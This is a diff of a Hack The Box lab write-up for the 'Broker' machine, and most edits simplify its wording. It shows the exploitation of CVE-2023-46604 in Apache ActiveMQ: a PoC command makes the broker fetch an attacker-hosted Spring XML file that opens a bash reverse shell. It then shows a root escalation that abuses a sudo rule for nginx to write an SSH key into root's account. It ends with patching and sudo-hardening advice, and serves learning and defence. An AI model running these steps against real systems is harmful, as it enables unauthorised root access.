@@ -1,7 +1,7 @@
 ---
 title: "Broker 📩"
 date: 2026-12-13
-summary: "An easy-difficulty Linux lab chaining CVE-2023-46604, an unauthenticated deserialization flaw in Apache ActiveMQ's OpenWire transport, for a shell as activemq, and a sudo rule for nginx that lets us start it as root with our own config and write an SSH key into root's account."
+summary: "An easy-difficulty Linux lab chaining CVE-2023-46604, a flaw in Apache ActiveMQ that needs no login, for a shell as activemq, and a sudo rule that lets us run nginx as root with our own config and write an SSH key into root's account."
 platforms: ["Hack The Box"]
 tags: ["Linux"]
 difficulty: "Easy"
@@ -11,7 +11,7 @@ cover:
   hidden: true
 ---
 
-In this walkthrough, we will be compromising Broker, an easy-difficulty Linux machine from Hack The Box. The engagement starts with VPN access to a single host and no credentials. Apart from SSH, most of what the host exposes belongs to Apache ActiveMQ 5.15.15, a message broker. That version is vulnerable to CVE-2023-46604, an unauthenticated deserialization flaw in its OpenWire transport, and we use it to have the broker load a Spring configuration from our host that starts a reverse shell as `activemq`. `sudo -l` shows `activemq` can run nginx as root with any arguments. Through a root nginx serving the whole filesystem with WebDAV `PUT` enabled, we write our SSH key into root's `authorized_keys`, and the key logs us in as root.
+In this walkthrough, we will be compromising Broker, an easy-difficulty Linux machine from Hack The Box. The engagement starts with VPN access to a single host and no credentials. Apart from SSH, most of what the host exposes belongs to Apache ActiveMQ 5.15.15, a message broker. That version has CVE-2023-46604, a flaw in its OpenWire protocol that needs no login, and we use it to make the broker download a config file from our host that starts a reverse shell as `activemq`. `sudo -l` shows `activemq` can run nginx as root with any options. Through a root nginx that shares the whole filesystem and lets us write files over the web, we put our SSH key in root's `authorized_keys` and log in as root.
 
 ![Broker machine card](images/machine-card.png)
 
@@ -88,7 +88,7 @@ PORT      STATE SERVICE    REASON         VERSION
 61616/tcp open  apachemq   syn-ack ttl 63 ActiveMQ OpenWire transport 5.15.15
 ```
 
-SSH is on 22, and most of the rest is Apache ActiveMQ. nginx on 80 and Jetty on 8161 both ask for basic auth in `ActiveMQRealm`, MQTT on 1883 lists ActiveMQ advisory topics, and STOMP on 61613 and OpenWire on 61616 identify as ActiveMQ. OpenWire reports version 5.15.15. Before turning to the web server, we check whether SSH accepts password authentication.
+SSH is on 22, and most of the other ports belong to ActiveMQ. nginx on 80 and Jetty on 8161 both ask for a username and password and name the login area `ActiveMQRealm`. Three messaging ports point to ActiveMQ too: MQTT on 1883 lists ActiveMQ topics, and STOMP on 61613 and OpenWire on 61616 name it directly. OpenWire also reports the version, 5.15.15. Before turning to the web server, we check whether SSH accepts password authentication.
 
 ```
 ssh root@10.129.230.87
@@ -128,7 +128,7 @@ Searching that version turns up CVE-2023-46604.
 
 ## Shell as activemq (user.txt)
 
-CVE-2023-46604 is an unauthenticated deserialization flaw in ActiveMQ's OpenWire transport, fixed for this release line in 5.15.16. When the broker reads an exception response off the wire, it builds whatever class the packet names, with the packet's message as the only argument, and never checks that the class is an exception. Exploits name Spring's `ClassPathXmlApplicationContext`, which is on ActiveMQ's classpath and loads a Spring configuration from the URL it is given, creating the objects the file defines. [rootsecdev's PoC](https://github.com/rootsecdev/CVE-2023-46604) sends that packet, so we clone it.
+CVE-2023-46604 is a deserialization flaw in OpenWire, the ActiveMQ protocol on port 61616, and exploiting it needs no login. It is fixed for this version line in 5.15.16. An OpenWire message can carry an error for the broker to rebuild: it names a Java class and a piece of text to build it with. The broker builds whatever class the message names, without checking that it is really an error. Exploits name a Spring class, `ClassPathXmlApplicationContext`, which ActiveMQ already includes. Given a URL, it downloads a Spring XML file and creates the objects the file describes. [rootsecdev's PoC](https://github.com/rootsecdev/CVE-2023-46604) sends that message, so we clone it.
 
 ```
 git clone https://github.com/rootsecdev/CVE-2023-46604.git
@@ -144,7 +144,7 @@ Receiving objects: 100% (28/28), 1.64 MiB | 1.99 MiB/s, done.
 Resolving deltas: 100% (12/12), done.
 ```
 
-We move into the clone, where `poc-linux.xml` defines a `ProcessBuilder` that starts a bash reverse shell as the file loads, and set our IP and port in it.
+We move into the clone. Its `poc-linux.xml` tells Spring to create a `ProcessBuilder`, a Java object that runs a command, and to start it as soon as the file loads. The command is a bash reverse shell, so we set our IP and port in it.
 
 ```
 cd CVE-2023-46604
@@ -210,7 +210,7 @@ go run main.go -i 10.129.230.87 -p 61616 -u http://10.10.15.34:8000/poc-linux.xm
 
 *rootsecdev's PoC sending the exception response that points the broker at poc-linux.xml*
 
-The hex is the exception response itself, carrying the Spring class name and our XML URL. Penelope catches a shell as `activemq`. The user flag is in `/home/activemq`.
+The long hex string is the message the PoC sends, carrying the Spring class name and our XML URL. Penelope catches a shell as `activemq`. The user flag is in `/home/activemq`.
 
 ![Shell as activemq and user.txt](images/user-flag.png)
 
@@ -236,9 +236,9 @@ User activemq may run the following commands on broker:
 
 *sudo -l showing activemq can run /usr/sbin/nginx as root without a password*
 
-`activemq` can run `/usr/sbin/nginx` as root with no password. The rule names no arguments, so sudo allows any.
+`activemq` can run `/usr/sbin/nginx` as root with no password. The rule lists no arguments, so sudo lets us add any we want.
 
-nginx loads whatever configuration `-c` names. A `user root;` line in that config keeps the worker processes, the ones that serve requests, running as root instead of an unprivileged account. [DylanGrl's script](https://gist.github.com/DylanGrl/ab497e2f01c7d672a80ab9561a903406) writes such a config, serving `/` on port 1339 with WebDAV `PUT` enabled, so one HTTP request can create or overwrite a file in any existing directory on the host. It then generates an SSH key pair, prints the private key, and `PUT`s the public key into `/root/.ssh/authorized_keys`. We copy the script into `poc2.sh` on Kali.
+Those include `-c`, which tells nginx to load a config file we choose. nginx handles requests with helper processes called workers, which normally run as a low-privilege user, and a `user root;` line in the config makes them run as root instead. [DylanGrl's script](https://gist.github.com/DylanGrl/ab497e2f01c7d672a80ab9561a903406) writes a config like that. It shares the whole filesystem (`/`) on port 1339 and turns on WebDAV `PUT`, so a single web request can create or overwrite a file in any folder that already exists. The script then makes an SSH key pair, prints the private key, and uses `PUT` to write the public key into `/root/.ssh/authorized_keys`, the file that lists which keys can log in as root. We copy the script into `poc2.sh` on Kali.
 
 ```
 cat poc2.sh
@@ -279,7 +279,7 @@ We serve it the same way.
 python3 -m http.server 8000
 ```
 
-ssh-keygen saves the key pair in the home folder, but the script reads it back from `.ssh` relative to where it runs, so in the `activemq` shell we move to `/home/activemq` before downloading it.
+ssh-keygen saves the keys in `.ssh` inside our home folder, but the script reads them from `.ssh` in whatever folder it runs from. So in the `activemq` shell we move to `/home/activemq`, our home folder, before downloading the script.
 
 ```
 cd /home/activemq
@@ -391,7 +391,7 @@ rU9WbYXtbkcz0AAAAPYWN0aXZlbXFAYnJva2VyAQIDBA==
 
 ssh-keygen asks where to save the key and for a passphrase, and we press Enter at each, taking the default path and no passphrase.
 
-nginx reports that it cannot bind 1339, but the script carries on, and we come back to why once we are root.
+nginx reports that it can't listen on port 1339. Error 98 means the address is already in use, so something else is listening there. The script carries on anyway, and we look at what holds the port once we are root.
 
 We copy the private key into `id_rsa` on Kali. SSH refuses to use a private key that other users can read, so we restrict it to our own account with `chmod 600`.
 
@@ -451,7 +451,7 @@ We are root, and the final flag is in `/root`.
 
 *An SSH session as root with root.txt listed in /root*
 
-As root, we can see what holds 1339. `ss` names the process, and `ps` shows its command line.
+As root we can see every process, so we check what is using port 1339. `ss` shows which program holds the port, and `ps` shows the command line and user for each nginx process.
 
 ```
 ss -tlnp | grep 1339
@@ -479,14 +479,14 @@ root        1531    1466  0 04:48 pts/1    00:00:00 grep --color=auto nginx
 
 ![nginx on 1339](images/nginx-1339.png)
 
-*ss and ps in the root session showing a root nginx running /tmp/nginx_pwn.conf on 1339, its workers also root*
+*ss and ps as root: an nginx started with /tmp/nginx_pwn.conf holds port 1339, and its workers run as root*
 
-An nginx master running as root with `-c /tmp/nginx_pwn.conf`, the file the script writes, already holds 1339 when our run starts nginx, which is why that bind fails. Its four workers run as root, matching the script's `worker_processes 4;` and `user root;`, while the other master, `/usr/sbin/nginx` from 03:51, runs its workers as `www-data`. The script's `PUT` reaches this nginx instead, and the root login above shows it landed.
+Port 1339 is already taken when our run starts nginx, which is why the bind fails. Together, `ss` and `ps` show what holds it: an nginx running as root and started with `/tmp/nginx_pwn.conf`, the same config file the script writes. Its four worker processes also run as root, matching the script's config (`worker_processes 4;` and `user root;`). The other nginx in the list, `/usr/sbin/nginx` started at 03:51, runs its workers as the low-privilege `www-data` user. So the script's `PUT` goes to the root nginx already listening on 1339, and our root login above proves the key landed.
 
 ## Final Thoughts
 
 The foothold came straight from the version. Once the console showed 5.15.15, I searched it and found CVE-2023-46604 and a working PoC. The nginx sudo rule took a second search, which turned up a short script that handles the whole escalation.
 
-ActiveMQ needs patching like any exposed service, and since the flaw needs no login, OpenWire on 61616 should answer only the hosts that use it. A sudo rule that names nginx with no arguments is root for whoever holds it, because nginx will load any config it is given, including one that keeps its workers running as root. The rule has to spell out the exact arguments the job needs, such as `-s reload`.
+ActiveMQ needs patching like any service on the network, and because this flaw needs no login, port 61616 should only accept connections from the systems that use it. A sudo rule that lets someone run nginx with any arguments gives them root, because they can hand it their own config with workers running as root. The rule should allow only the exact command the job needs, such as `nginx -s reload`.
 
 — 0xB1rd
